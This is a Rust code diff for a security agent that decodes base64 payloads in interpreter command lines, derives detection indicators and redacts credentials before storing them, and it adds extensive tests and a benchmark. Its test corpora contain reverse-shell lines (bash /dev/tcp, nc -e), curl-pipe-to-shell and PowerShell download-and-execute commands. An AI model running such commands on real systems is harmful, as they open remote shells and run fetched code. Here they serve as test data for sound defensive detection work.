@@ -233,25 +233,16 @@ pub fn interpreter_context(comm: &str, exe: &str, cmdline: &str) -> Option<Inter
     let lang = interpreter_lang(comm, exe)?;
     let inline_script = inline_script_arg(cmdline);
     let decoded_payloads = decode_base64_blobs(cmdline);
-    let indicators = script_indicators(cmdline, &inline_script, &decoded_payloads);
+    let indicators = clear_indicators(cmdline, &inline_script, &decoded_payloads);
     // Indicators are taken from the clear text above; what is kept and shipped
-    // is redacted (TRAPD-Agent#403). The command line itself already is.
-    // Shell syntax only for shells: in Python, Perl, Ruby, Node … a
-    // `--password=x` inside a string literal is no option.
-    let shell = matches!(lang, "bash" | "sh" | "zsh");
-    let redact = |s: String| {
-        let clean = if shell {
-            trapd_schema::redact_unix::script(&s)
-        } else {
-            trapd_schema::redact_unix::source(&s)
-        };
-        match clean {
-            std::borrow::Cow::Owned(clean) => clean,
-            std::borrow::Cow::Borrowed(_) => s,
-        }
-    };
-    let inline_script = inline_script.map(redact);
-    let decoded_payloads: Vec<String> = decoded_payloads.into_iter().map(redact).collect();
+    // is redacted (TRAPD-Agent#403). The command line is redacted by
+    // `redact_unix::args`; base64 blobs in it are TRAPD-Agent#423.
+    // Redact first, then cut to MAX_SCRIPT_LEN, so a credential straddling
+    // the cut keeps the context the redactor needs. Work is bounded by the
+    // limits below; past any of them content is replaced, never passed on
+    // unscanned. Decoded payloads are almost always piped to a shell or
+    // `os.system`, so they get shell rules whatever the outer interpreter is.
+    let (inline_script, decoded_payloads) = redact_context(lang, inline_script, decoded_payloads);
 
     // Only emit when we actually learned something beyond "this is an interpreter".
     if inline_script.is_none() && decoded_payloads.is_empty() && indicators.is_empty() {
@@ -265,6 +256,209 @@ pub fn interpreter_context(comm: &str, exe: &str, cmdline: &str) -> Option<Inter
     })
 }
 
+/// The inline script and decoded payloads as they are stored: redacted, then
+/// cut, all within one WORK_BUDGET per event.
+fn redact_context(
+    lang: &str,
+    inline_script: Option<String>,
+    decoded_payloads: Vec<String>,
+) -> (Option<String>, Vec<String>) {
+    // Decoded payloads first: they are the evidence an analyst needs, and the
+    // inline script repeats their blobs, which then may no longer fit.
+    let mut budget = WORK_BUDGET;
+    let decoded_payloads = decoded_payloads
+        .into_iter()
+        .map(|s| redact_then_truncate("sh", s, &mut budget))
+        .collect();
+    let inline_script = inline_script.map(|s| redact_then_truncate(lang, s, &mut budget));
+    (inline_script, decoded_payloads)
+}
+
+/// `text` with its credentials redacted by the shared redactor.
+///
+/// Shell syntax only for shells and PowerShell: in Python, Perl, Ruby, Node …
+/// a `--password=x` inside a string literal is no option, while PowerShell
+/// passes credentials as `-Password x` parameters. Language-neutral forms (URL
+/// userinfo, `Authorization:` headers) are redacted for every language.
+fn redact_script(lang: &str, text: String) -> String {
+    use std::borrow::Cow;
+    use trapd_schema::redact_unix::{script, source};
+    let shell = matches!(lang, "bash" | "sh" | "zsh" | "powershell");
+    let shelled = if shell {
+        script(&text)
+    } else {
+        Cow::Borrowed(text.as_str())
+    };
+    let clean = match source(&shelled) {
+        Cow::Owned(clean) => clean,
+        Cow::Borrowed(_) => match shelled {
+            Cow::Owned(clean) => clean,
+            Cow::Borrowed(_) => return text,
+        },
+    };
+    clean
+}
+
+// Hard limits of the interpreter-context redaction (TRAPD-Agent#403). Every
+// scan is linear in its input, so these bound the work per process event:
+// WORK_BUDGET caps the total, the others single texts, blobs and nesting.
+// Past a limit the affected text or blob is replaced by the marker.
+
+/// Longest inline script or decoded payload that is scanned; a longer one is
+/// stored as the marker alone.
+const MAX_SCAN_LEN: usize = 8 * 1024;
+
+/// Longest base64 blob that is decoded (its text fits MAX_SCAN_LEN). A longer
+/// blob in stored text is masked: it cannot be cleared.
+const MAX_BLOB_CHARS: usize = MAX_SCAN_LEN / 3 * 4;
+
+/// Nesting levels of base64 looked into (`echo B64(echo B64(secret) | …)`).
+/// A blob still decodable at the last level is masked.
+const BLOB_DEPTH: usize = 3;
+
+/// Bytes scanned or decoded per process event, over the inline script, all
+/// payloads, blobs and nesting levels. A text or blob met once it is spent is
+/// replaced by the marker. Sized so the worst case stays near 2 ms (bench).
+const WORK_BUDGET: usize = 16 * 1024;
+
+/// Redact (credentials, then secret-bearing blobs) the whole text, then cut
+/// it to MAX_SCRIPT_LEN.
+fn redact_then_truncate(lang: &str, text: String, budget: &mut usize) -> String {
+    if text.len() > MAX_SCAN_LEN || text.len() > *budget {
+        return trapd_schema::redact_unix::MARKER.to_string();
+    }
+    *budget -= text.len();
+    let clean = mask_secret_blobs(lang, redact_script(lang, text), BLOB_DEPTH, budget);
+    truncate(&clean, MAX_SCRIPT_LEN)
+}
+
+/// Replace base64 blobs in a (redacted) script whose decoded text holds a
+/// credential, also inside nested blobs, or that cannot be checked within
+/// the limits: the redacted decoded copy is shipped in `decoded_payloads`,
+/// the encoded copy would carry the secret past the redactor.
+fn mask_secret_blobs(lang: &str, script: String, depth: usize, budget: &mut usize) -> String {
+    let ranges = secret_blobs(lang, &script, depth, budget);
+    if ranges.is_empty() {
+        return script;
+    }
+    let mut out = String::with_capacity(script.len());
+    let mut copied = 0;
+    for r in ranges {
+        out.push_str(&script[copied..r.start]);
+        out.push_str(trapd_schema::redact_unix::MARKER);
+        copied = r.end;
+    }
+    out.push_str(&script[copied..]);
+    out
+}
+
+/// Byte ranges of the base64 blobs in `script` to mask.
+fn secret_blobs(
+    lang: &str,
+    script: &str,
+    depth: usize,
+    budget: &mut usize,
+) -> Vec<std::ops::Range<usize>> {
+    let mut ranges = Vec::new();
+    let mut word_at = 0;
+    // Offsets from the separators themselves: whitespace may be wider than
+    // one byte.
+    for (sep_at, sep) in script
+        .match_indices(is_blob_separator)
+        .chain(std::iter::once((script.len(), "")))
+    {
+        let tok = &script[word_at..sep_at];
+        let start = word_at;
+        word_at = sep_at + sep.len();
+        let trimmed = tok.trim_matches('`');
+        // `NAME=<b64>`: `=` is base64 padding only at the end.
+        let trimmed = match trimmed.find('=') {
+            Some(at) if !trimmed[at..].bytes().all(|b| b == b'=') => &trimmed[at + 1..],
+            _ => trimmed,
+        };
+        if !is_blob_like(trimmed) {
+            continue;
+        }
+        let range = start + tok.find(trimmed).unwrap_or(0)
+            ..start + tok.find(trimmed).unwrap_or(0) + trimmed.len();
+        // Decoding plus the two redactor scans of the decoded text.
+        let cost = trimmed.len() / 4 * 3 * 3;
+        if trimmed.len() > MAX_BLOB_CHARS || cost > *budget {
+            ranges.push(range);
+            continue;
+        }
+        *budget -= cost;
+        let Some(text) = decode_blob(trimmed) else {
+            continue;
+        };
+        let holds_secret = depth == 0
+            || redact_script("sh", text.clone()) != text
+            || redact_script(lang, text.clone()) != text
+            || !secret_blobs(lang, &text, depth - 1, budget).is_empty();
+        if holds_secret {
+            ranges.push(range);
+        }
+    }
+    ranges
+}
+
+fn is_blob_separator(c: char) -> bool {
+    c.is_whitespace()
+        || matches!(
+            c,
+            '\'' | '"' | '(' | ')' | ',' | '|' | ';' | '&' | '<' | '>'
+        )
+}
+
+/// Long enough and only from the base64 alphabet, with some letters so a long
+/// number is not mistaken for base64.
+fn is_blob_like(s: &str) -> bool {
+    s.len() >= 16
+        && s.bytes()
+            .all(|b| b.is_ascii_alphanumeric() || b == b'+' || b == b'/' || b == b'=')
+        && s.bytes().any(|b| b.is_ascii_alphabetic())
+}
+
+/// Decode a whole base64 blob (whole quads) to text when it is a script:
+/// printable ASCII/UTF-8 or UTF-16LE (what PowerShell `-EncodedCommand`
+/// takes). Not truncated: callers redact first. Bounded by the command line
+/// (MAX_CMDLINE_BYTES); the redaction path checks MAX_BLOB_CHARS first.
+fn decode_blob(blob: &str) -> Option<String> {
+    use base64::Engine as _;
+    let quads = &blob[..blob.len() / 4 * 4];
+    let bytes = base64::engine::general_purpose::STANDARD
+        .decode(quads)
+        .ok()?;
+    utf16le_text(&bytes).or_else(|| mostly_printable(&bytes))
+}
+
+/// UTF-16LE text whose code units are mostly ASCII (every high byte zero),
+/// as PowerShell encodes `-EncodedCommand`.
+fn utf16le_text(bytes: &[u8]) -> Option<String> {
+    // A trailing odd byte is no code unit; ignore it.
+    let (units, _) = bytes.as_chunks::<2>();
+    if units.len() < 2 {
+        return None;
+    }
+    let ascii_units = units.iter().filter(|u| u[1] == 0 && u[0] != 0).count();
+    if (ascii_units as f64) / (units.len() as f64) < 0.85 {
+        return None;
+    }
+    let decoded: Vec<u16> = units.iter().map(|u| u16::from_le_bytes(*u)).collect();
+    mostly_printable(String::from_utf16_lossy(&decoded).as_bytes())
+}
+
+/// Indicators over the clear (unredacted) texts, each cut to MAX_SCRIPT_LEN
+/// as the detector always saw them; redaction never feeds into detection.
+fn clear_indicators(cmdline: &str, inline: &Option<String>, decoded: &[String]) -> Vec<String> {
+    let inline = inline.as_deref().map(|s| truncate(s, MAX_SCRIPT_LEN));
+    let decoded: Vec<String> = decoded
+        .iter()
+        .map(|s| truncate(s, MAX_SCRIPT_LEN))
+        .collect();
+    script_indicators(cmdline, &inline, &decoded)
+}
+
 /// Pull the argument following `-c` / `-e` / `-E` (inline program flags shared by
 /// python/perl/ruby/node/bash/sh). Returns the remainder of the command line
 /// after the flag, which is the script body.
@@ -274,7 +468,7 @@ fn inline_script_arg(cmdline: &str) -> Option<String> {
         if matches!(*tok, "-c" | "-e" | "-E") {
             if let Some(rest) = toks.get(i + 1..) {
                 if !rest.is_empty() {
-                    return Some(truncate(&rest.join(" "), MAX_SCRIPT_LEN));
+                    return Some(rest.join(" "));
                 }
             }
         }
@@ -286,23 +480,18 @@ fn inline_script_arg(cmdline: &str) -> Option<String> {
 /// UTF-8 (lossy) preview. Catches the `echo <b64> | base64 -d | sh` family and
 /// `python -c "...b64decode('...')..."` droppers.
 fn decode_base64_blobs(cmdline: &str) -> Vec<String> {
-    use base64::Engine as _;
     let mut out = Vec::new();
-    for tok in
-        cmdline.split(|c: char| c.is_whitespace() || matches!(c, '\'' | '"' | '(' | ')' | ','))
-    {
+    for tok in cmdline.split(is_blob_separator) {
         let candidate = tok.trim_matches(|c| matches!(c, '\'' | '"' | '`'));
         if !looks_base64(candidate) {
             continue;
         }
-        if let Ok(bytes) = base64::engine::general_purpose::STANDARD.decode(candidate) {
-            // Keep only payloads that decode to mostly-printable text — random
-            // binary blobs are noise here.
-            if let Some(text) = mostly_printable(&bytes) {
-                out.push(truncate(&text, MAX_SCRIPT_LEN));
-                if out.len() >= 8 {
-                    break;
-                }
+        // Keep only payloads that decode to mostly-printable text — random
+        // binary blobs are noise here.
+        if let Some(text) = decode_blob(candidate) {
+            out.push(text);
+            if out.len() >= 8 {
+                break;
             }
         }
     }
@@ -716,6 +905,503 @@ mod tests {
             .decoded_payloads
             .iter()
             .any(|p| p.contains("-p***redacted***")));
+    }
+
+    // ── TRAPD-Agent#403: synthetic placeholder secrets only ──────────────
+
+    use trapd_schema::redact_unix::MARKER;
+
+    fn utf16le_b64(text: &str) -> String {
+        use base64::Engine as _;
+        let bytes: Vec<u8> = text.encode_utf16().flat_map(u16::to_le_bytes).collect();
+        base64::engine::general_purpose::STANDARD.encode(bytes)
+    }
+
+    fn assert_no_secret(i: &InterpreterContext, secret: &str) {
+        let stored = format!("{:?} {:?}", i.inline_script, i.decoded_payloads);
+        assert!(!stored.contains(secret), "{stored}");
+    }
+
+    #[test]
+    fn powershell_inline_parameters_are_redacted() {
+        let cmdline = "pwsh -c Connect-Thing -Password Syn7hetic -ApiKey Syn7heticKey; \
+                       Invoke-RestMethod https://u:Syn7heticPw@h/x";
+        let i = interpreter_context("pwsh", "/usr/bin/pwsh", cmdline).unwrap();
+        assert_eq!(i.lang, "powershell");
+        assert_no_secret(&i, "Syn7hetic");
+        let script = i.inline_script.unwrap();
+        assert!(script.contains("Connect-Thing -Password"), "{script}");
+    }
+
+    #[test]
+    fn powershell_encoded_command_is_decoded_and_redacted() {
+        let b64 = utf16le_b64(
+            "$c = New-Object Net.WebClient; $c.Credentials = 'x'; \
+             Invoke-WebRequest https://admin:Syn7hetic@h/p -Token Syn7heticTok",
+        );
+        let cmdline = format!("pwsh -NoProfile -e {b64}");
+        let i = interpreter_context("pwsh", "/usr/bin/pwsh", &cmdline).unwrap();
+        assert!(
+            i.decoded_payloads
+                .iter()
+                .any(|p| p.contains("Invoke-WebRequest")),
+            "{:?}",
+            i.decoded_payloads
+        );
+        assert_no_secret(&i, "Syn7hetic");
+    }
+
+    #[test]
+    fn encoded_copy_of_a_redacted_payload_is_not_kept_in_the_inline_script() {
+        use base64::Engine as _;
+        let b64 = base64::engine::general_purpose::STANDARD
+            .encode("curl -H 'Authorization: Bearer Syn7hetic' https://h/x");
+        for (comm, exe) in [("python3", "/usr/bin/python3"), ("bash", "/bin/bash")] {
+            let cmdline =
+                format!("{comm} -c import base64,os; os.system(base64.b64decode('{b64}'))");
+            let i = interpreter_context(comm, exe, &cmdline).unwrap();
+            let script = i.inline_script.clone().unwrap();
+            assert!(!script.contains(&b64), "{comm}: {script}");
+            assert!(script.contains("b64decode("), "{comm}: {script}");
+            assert_no_secret(&i, "Syn7hetic");
+        }
+    }
+
+    #[test]
+    fn harmless_encoded_payload_stays_in_the_inline_script() {
+        use base64::Engine as _;
+        let b64 =
+            base64::engine::general_purpose::STANDARD.encode("echo hello from a decoded script");
+        let cmdline = format!("bash -c echo {b64} | base64 -d | sh");
+        let i = interpreter_context("bash", "/bin/bash", &cmdline).unwrap();
+        assert!(i.inline_script.unwrap().contains(&b64));
+    }
+
+    #[test]
+    fn secret_past_the_scan_window_is_not_stored() {
+        // Redaction runs on the whole text, the cut comes after it.
+        let filler = "x".repeat(MAX_SCRIPT_LEN);
+        let cmdline = format!("bash -c echo {filler}; mysql -pSyn7hetic");
+        let i = interpreter_context("bash", "/bin/bash", &cmdline).unwrap();
+        assert_no_secret(&i, "Syn7hetic");
+        let big = base64_of_len(64 * 1024);
+        let cmdline = format!("bash -c echo {big} | base64 -d | sh");
+        let i = interpreter_context("bash", "/bin/bash", &cmdline).unwrap();
+        assert!(i
+            .decoded_payloads
+            .iter()
+            .all(|p| p.len() <= MAX_SCRIPT_LEN + 3));
+        assert_no_secret(&i, "Syn7hetic");
+    }
+
+    fn b64(text: &str) -> String {
+        use base64::Engine as _;
+        base64::engine::general_purpose::STANDARD.encode(text)
+    }
+
+    #[test]
+    fn secret_at_the_start_of_a_blob_cut_by_truncation_is_masked() {
+        let mut payload = "mysql -pSyn7hetic; ".to_string();
+        payload.push_str(&"echo a; ".repeat(1000));
+        let cmdline = format!("bash -c echo {} | base64 -d | sh", b64(&payload));
+        let i = interpreter_context("bash", "/bin/bash", &cmdline).unwrap();
+        let script = i.inline_script.clone().unwrap();
+        assert!(
+            !script.contains(&b64("mysql -pSyn7hetic")[..12]),
+            "{script}"
+        );
+        assert_no_secret(&i, "Syn7hetic");
+    }
+
+    #[test]
+    fn long_powershell_encoded_command_is_decoded() {
+        let mut text = "Invoke-WebRequest https://admin:Syn7hetic@h/p; ".to_string();
+        text.push_str(&"Write-Output a; ".repeat(400));
+        let cmdline = format!("pwsh -e {}", utf16le_b64(&text));
+        let i = interpreter_context("pwsh", "/usr/bin/pwsh", &cmdline).unwrap();
+        assert!(
+            i.decoded_payloads
+                .iter()
+                .any(|p| p.contains("Invoke-WebRequest")),
+            "{:?}",
+            i.decoded_payloads
+        );
+        assert_no_secret(&i, "Syn7hetic");
+        assert!(!i.inline_script.unwrap().contains(&utf16le_b64(&text)[..64]));
+    }
+
+    #[test]
+    fn nested_blobs_holding_a_secret_are_masked() {
+        let inner = b64("mysql -pSyn7hetic db");
+        let outer = b64(&format!("echo {inner} | base64 -d | sh"));
+        let cmdline = format!("bash -c echo {outer} | base64 -d | sh");
+        let i = interpreter_context("bash", "/bin/bash", &cmdline).unwrap();
+        let stored = format!("{:?} {:?}", i.inline_script, i.decoded_payloads);
+        assert!(
+            !stored.contains(&outer) && !stored.contains(&inner),
+            "{stored}"
+        );
+    }
+
+    #[test]
+    fn shell_payload_decoded_by_python_gets_shell_rules() {
+        let blob = b64("mysql -pSyn7hetic db");
+        let cmdline = format!("python3 -c import os,base64; os.system(base64.b64decode('{blob}'))");
+        let i = interpreter_context("python3", "/usr/bin/python3", &cmdline).unwrap();
+        assert!(!i.decoded_payloads.is_empty());
+        assert_no_secret(&i, "Syn7hetic");
+        assert!(!i.inline_script.unwrap().contains(&blob));
+    }
+
+    #[test]
+    fn blob_glued_to_a_pipe_is_decoded_and_masked() {
+        let blob = b64("mysql -pSyn7hetic db");
+        let cmdline = format!("bash -c echo {blob}|base64 -d|sh");
+        let i = interpreter_context("bash", "/bin/bash", &cmdline).unwrap();
+        assert!(!i.decoded_payloads.is_empty());
+        assert!(!i.inline_script.clone().unwrap().contains(&blob));
+        assert_no_secret(&i, "Syn7hetic");
+    }
+
+    #[test]
+    fn secret_straddling_the_store_limit_is_redacted_before_the_cut() {
+        for pad in 0..40 {
+            let filler = "x".repeat(MAX_SCRIPT_LEN - 30 - pad);
+            for tail in [
+                "curl https://admin:Syn7heticPassword@h/x",
+                "mysql -pSyn7heticPassword db",
+            ] {
+                let cmdline = format!("bash -c echo {filler}; {tail}");
+                let i = interpreter_context("bash", "/bin/bash", &cmdline).unwrap();
+                assert_no_secret(&i, "Syn7het");
+            }
+        }
+    }
+
+    #[test]
+    fn multibyte_text_at_the_limits_does_not_panic_or_leak() {
+        for pad in 0..4 {
+            let filler = "ü".repeat((MAX_SCRIPT_LEN - pad) / 2);
+            let cmdline = format!("bash -c echo {filler}\u{3000}mysql -pSyn7hetic");
+            let i = interpreter_context("bash", "/bin/bash", &cmdline).unwrap();
+            assert_no_secret(&i, "Syn7hetic");
+        }
+        let big = "€".repeat(MAX_SCAN_LEN / 3 + 1);
+        let i = interpreter_context("bash", "/bin/bash", &format!("bash -c {big}")).unwrap();
+        assert_eq!(i.inline_script.as_deref(), Some(MARKER));
+    }
+
+    #[test]
+    fn text_over_the_scan_limit_is_replaced_whole() {
+        let cmdline = format!(
+            "bash -c echo {}; mysql -pSyn7hetic",
+            "a ".repeat(MAX_SCAN_LEN)
+        );
+        let i = interpreter_context("bash", "/bin/bash", &cmdline).unwrap();
+        assert_eq!(i.inline_script.as_deref(), Some(MARKER));
+        assert_no_secret(&i, "Syn7hetic");
+    }
+
+    #[test]
+    fn blob_over_the_decode_limit_is_masked() {
+        let blob = "QUFB".repeat(MAX_BLOB_CHARS / 4 + 1);
+        let script = format!("echo {blob} | base64 -d | sh");
+        let mut budget = WORK_BUDGET;
+        let out = mask_secret_blobs("sh", script, BLOB_DEPTH, &mut budget);
+        assert_eq!(out, format!("echo {MARKER} | base64 -d | sh"));
+    }
+
+    #[test]
+    fn spent_work_budget_masks_the_rest() {
+        let harmless = b64("echo hello from a decoded script");
+        let script = format!("echo {harmless}; echo {harmless}");
+        let mut budget = harmless.len() / 4 * 3 * 3; // enough for one blob only
+        let out = mask_secret_blobs("sh", script, BLOB_DEPTH, &mut budget);
+        assert_eq!(out, format!("echo {harmless}; echo {MARKER}"));
+    }
+
+    #[test]
+    fn assignment_prefixed_blob_with_secret_is_masked() {
+        let blob = b64("mysql -pSyn7hetic");
+        let cmdline = format!("bash -c export T={blob}; echo $T | base64 -d | sh");
+        let i = interpreter_context("bash", "/bin/bash", &cmdline).unwrap();
+        let inline = i.inline_script.unwrap();
+        assert!(!inline.contains(&blob), "{inline}");
+        assert!(inline.contains(&format!("T={MARKER}")), "{inline}");
+    }
+
+    #[test]
+    fn spent_work_budget_replaces_later_texts() {
+        // Each text fits MAX_SCAN_LEN, two fit WORK_BUDGET; payloads go first.
+        let filler = "echo a; ".repeat(MAX_SCAN_LEN / 8 - 8);
+        let payload = format!("mysql -pSyn7hetic; {filler}");
+        let (inline, payloads) =
+            redact_context("sh", Some(payload.clone()), vec![payload.clone(); 3]);
+        assert!(payloads[0] != MARKER && !payloads[0].contains("Syn7hetic"));
+        assert!(payloads[1] != MARKER && !payloads[1].contains("Syn7hetic"));
+        assert_eq!(payloads[2], MARKER);
+        assert_eq!(inline.as_deref(), Some(MARKER));
+    }
+
+    #[test]
+    fn blob_still_decodable_at_the_depth_limit_is_masked() {
+        let mut blob = b64("echo innermost text, no secret here");
+        for _ in 0..BLOB_DEPTH {
+            blob = b64(&format!("echo {blob} | base64 -d | sh"));
+        }
+        let cmdline = format!("bash -c echo {blob} | base64 -d | sh");
+        let i = interpreter_context("bash", "/bin/bash", &cmdline).unwrap();
+        assert!(!i.inline_script.unwrap().contains(&blob));
+        // One level less is cleared and kept.
+        let mut blob = b64("echo innermost text, no secret here");
+        for _ in 0..BLOB_DEPTH - 1 {
+            blob = b64(&format!("echo {blob} | base64 -d | sh"));
+        }
+        let cmdline = format!("bash -c echo {blob} | base64 -d | sh");
+        let i = interpreter_context("bash", "/bin/bash", &cmdline).unwrap();
+        assert!(i.inline_script.unwrap().contains(&blob));
+    }
+
+    #[test]
+    fn invalid_base64_is_kept_and_not_decoded() {
+        for bad in [
+            "QUJD=RUZHSElKS0xNTk9Q",
+            "AAAA====BBBBCCCCDDDD",
+            "abcdefghijklmnop!x",
+        ] {
+            let cmdline = format!("bash -c echo {bad} | base64 -d | sh");
+            let i = interpreter_context("bash", "/bin/bash", &cmdline).unwrap();
+            assert!(
+                i.decoded_payloads.is_empty(),
+                "{bad}: {:?}",
+                i.decoded_payloads
+            );
+            assert!(i.inline_script.unwrap().contains(bad));
+        }
+    }
+
+    #[test]
+    fn redaction_does_not_change_detection() {
+        let corpus = [
+            ("bash", "/bin/bash", "bash -c bash -i >& /dev/tcp/10.0.0.1/4444 0>&1".to_string()),
+            ("bash", "/bin/bash", format!("bash -c echo {} | base64 -d | sh", b64("mysql -pSyn7hetic; curl -s https://u:Syn7hetic@h/x | sh"))),
+            ("python3", "/usr/bin/python3", format!("python3 -c import os,base64; os.system(base64.b64decode('{}'))", b64("nc -e /bin/sh 10.0.0.1 4444 --password Syn7hetic"))),
+            ("pwsh", "/usr/bin/pwsh", format!("pwsh -e {}", utf16le_b64("IEX (New-Object Net.WebClient).DownloadString('https://u:Syn7hetic@h/a.ps1')"))),
+            ("bash", "/bin/bash", format!("bash -c {} curl https://u:Syn7hetic@h/x | sh", "y".repeat(MAX_SCRIPT_LEN))),
+        ];
+        for (comm, exe, cmdline) in corpus {
+            let clear_inline = inline_script_arg(&cmdline);
+            let clear_decoded = decode_base64_blobs(&cmdline);
+            let i = interpreter_context(comm, exe, &cmdline).unwrap();
+            assert_eq!(
+                i.indicators,
+                clear_indicators(&cmdline, &clear_inline, &clear_decoded),
+                "{cmdline}"
+            );
+            assert_no_secret(&i, "Syn7hetic");
+        }
+    }
+
+    #[test]
+    fn legitimate_content_is_kept() {
+        let sha = "3b9c2f4e5a6b7c8d9e0f1a2b3c4d5e6f7a8b9c0d1e2f3a4b5c6d7e8f9a0b1c2d";
+        let bin = {
+            use base64::Engine as _;
+            let bytes: Vec<u8> = (0..48u8)
+                .map(|b| b.wrapping_mul(97).wrapping_add(200))
+                .collect();
+            base64::engine::general_purpose::STANDARD.encode(bytes)
+        };
+        let harmless = b64("echo hello from a decoded script");
+        let script = format!(
+            "tar -xzf /tmp/a.tgz -C /opt/app && grep -rn token_count /var/log/app.log; \
+             sha256sum {sha}; echo {bin}; echo {harmless} | base64 -d | sh; \
+             cat /etc/passwd | head -n 3"
+        );
+        let cmdline = format!("bash -c {script}");
+        let i = interpreter_context("bash", "/bin/bash", &cmdline).unwrap();
+        assert_eq!(i.inline_script.as_deref(), Some(script.as_str()));
+        assert!(i
+            .decoded_payloads
+            .iter()
+            .any(|p| p.contains("hello from a decoded script")));
+        let py = "import hashlib; print(hashlib.sha256(b'--key-file').hexdigest())";
+        let i = interpreter_context("python3", "/usr/bin/python3", &format!("python3 -c {py}"))
+            .unwrap();
+        assert_eq!(i.inline_script.as_deref(), Some(py));
+        let ps = "Get-ChildItem -Path C:/Users -Recurse -Filter *.log";
+        let i = interpreter_context("pwsh", "/usr/bin/pwsh", &format!("pwsh -c {ps}")).unwrap();
+        assert_eq!(i.inline_script.as_deref(), Some(ps));
+    }
+
+    /// Timing over a corpus of typical and worst-case command lines. Run with
+    /// `cargo test --release ... redaction_bench -- --ignored --nocapture`.
+    #[test]
+    #[ignore]
+    fn redaction_bench() {
+        let mut corpus: Vec<(&str, &str, String)> = vec![
+            (
+                "bash",
+                "/bin/bash",
+                "bash -c ls -la /var/log && systemctl status nginx".into(),
+            ),
+            (
+                "bash",
+                "/bin/bash",
+                "bash -c mysql -uroot -pSyn7hetic app -e 'select 1'".into(),
+            ),
+            (
+                "sh",
+                "/bin/sh",
+                format!(
+                    "sh -c echo {} | base64 -d | sh",
+                    b64("curl -s https://u:Syn7hetic@h/x | sh")
+                ),
+            ),
+            (
+                "python3",
+                "/usr/bin/python3",
+                "python3 -c import sys; print(sys.version)".into(),
+            ),
+            (
+                "python3",
+                "/usr/bin/python3",
+                format!(
+                    "python3 -c import os,base64; os.system(base64.b64decode('{}'))",
+                    b64("id; uname -a")
+                ),
+            ),
+            (
+                "pwsh",
+                "/usr/bin/pwsh",
+                "pwsh -c Get-Process | Sort-Object CPU -Descending | Select -First 5".into(),
+            ),
+            (
+                "pwsh",
+                "/usr/bin/pwsh",
+                format!(
+                    "pwsh -e {}",
+                    utf16le_b64(
+                        "Invoke-WebRequest https://u:Syn7hetic@h/a -OutFile a.ps1; ./a.ps1"
+                    )
+                ),
+            ),
+        ];
+        let typical = corpus.len();
+        corpus.push((
+            "bash",
+            "/bin/bash",
+            format!("bash -c {}", "echo -p --token x ".repeat(3500)),
+        ));
+        // Just inside the limits: the most work a single event can cost.
+        corpus.push((
+            "bash",
+            "/bin/bash",
+            format!(
+                "bash -c {}",
+                "echo -p --token x ".repeat(MAX_SCAN_LEN / 18 - 2)
+            ),
+        ));
+        corpus.push((
+            "bash",
+            "/bin/bash",
+            format!(
+                "bash -c echo {} | base64 -d | sh",
+                b64(&"echo -p --token x; ".repeat(MAX_SCAN_LEN / 19 - 2))
+            ),
+        ));
+        corpus.push((
+            "bash",
+            "/bin/bash",
+            format!(
+                "bash -c echo {} | base64 -d | sh",
+                b64(&"echo a; ".repeat(8000))
+            ),
+        ));
+        let mut nested = b64("mysql -pSyn7hetic");
+        for _ in 0..BLOB_DEPTH {
+            nested = b64(&format!("echo {nested} | base64 -d | sh"));
+        }
+        corpus.push((
+            "bash",
+            "/bin/bash",
+            format!("bash -c {}", format!("echo {nested}; ").repeat(20)),
+        ));
+        for (name, range) in [("typical", 0..typical), ("worst", typical..corpus.len())] {
+            // Redaction alone (TRAPD-Agent#403), without parsing and indicators.
+            let inputs: Vec<_> = corpus[range.clone()]
+                .iter()
+                .map(|(comm, exe, cmd)| {
+                    let lang = interpreter_lang(comm, exe).unwrap();
+                    (lang, inline_script_arg(cmd), decode_base64_blobs(cmd))
+                })
+                .collect();
+            let mut ns = Vec::new();
+            for _ in 0..200 {
+                for (lang, inline, decoded) in &inputs {
+                    let (inline, decoded) = (inline.clone(), decoded.clone());
+                    let t = std::time::Instant::now();
+                    std::hint::black_box(redact_context(lang, inline, decoded));
+                    ns.push(t.elapsed().as_nanos());
+                }
+            }
+            ns.sort_unstable();
+            println!(
+                "{name} redaction only: p50 {} us, p99 {} us",
+                ns[ns.len() / 2] / 1000,
+                ns[ns.len() * 99 / 100] / 1000
+            );
+
+            let mut ns = Vec::new();
+            let mut bytes = 0usize;
+            let start = std::time::Instant::now();
+            for _ in 0..200 {
+                for (comm, exe, cmd) in &corpus[range.clone()] {
+                    let t = std::time::Instant::now();
+                    std::hint::black_box(interpreter_context(comm, exe, cmd));
+                    ns.push(t.elapsed().as_nanos());
+                    bytes += cmd.len();
+                }
+            }
+            let total = start.elapsed().as_secs_f64();
+            ns.sort_unstable();
+            println!(
+                "{name}: p50 {} us, p99 {} us, {:.0} calls/s, {:.1} MB/s",
+                ns[ns.len() / 2] / 1000,
+                ns[ns.len() * 99 / 100] / 1000,
+                ns.len() as f64 / total,
+                bytes as f64 / total / 1e6
+            );
+        }
+    }
+
+    fn base64_of_len(n: usize) -> String {
+        use base64::Engine as _;
+        let mut payload = "echo a; ".repeat(n / 8);
+        payload.push_str("mysql -pSyn7hetic");
+        base64::engine::general_purpose::STANDARD.encode(payload)
+    }
+
+    #[test]
+    fn malformed_input_does_not_panic() {
+        let odd_utf16 = {
+            use base64::Engine as _;
+            base64::engine::general_purpose::STANDARD.encode([
+                b'a', 0, b'b', 0, 0xD8, 0xD8, b'c', 0, b'd', 0, b'e', 0, b'f', 0, b'g', 0, b'h',
+            ])
+        };
+        for cmdline in [
+            "pwsh -e".to_string(),
+            "pwsh -e ====================".to_string(),
+            format!("pwsh -e {odd_utf16}"),
+            "bash -c \u{0}\u{a0}--password\u{3000}".to_string(),
+            format!("bash -c {}", "'\"$(`".repeat(5000)),
+            format!("python3 -c {}", "ü".repeat(10_000)),
+        ] {
+            let _ = interpreter_context("pwsh", "/usr/bin/pwsh", &cmdline);
+            let _ = interpreter_context("bash", "/bin/bash", &cmdline);
+            let _ = interpreter_context("python3", "/usr/bin/python3", &cmdline);
+        }
     }
 
     #[test]
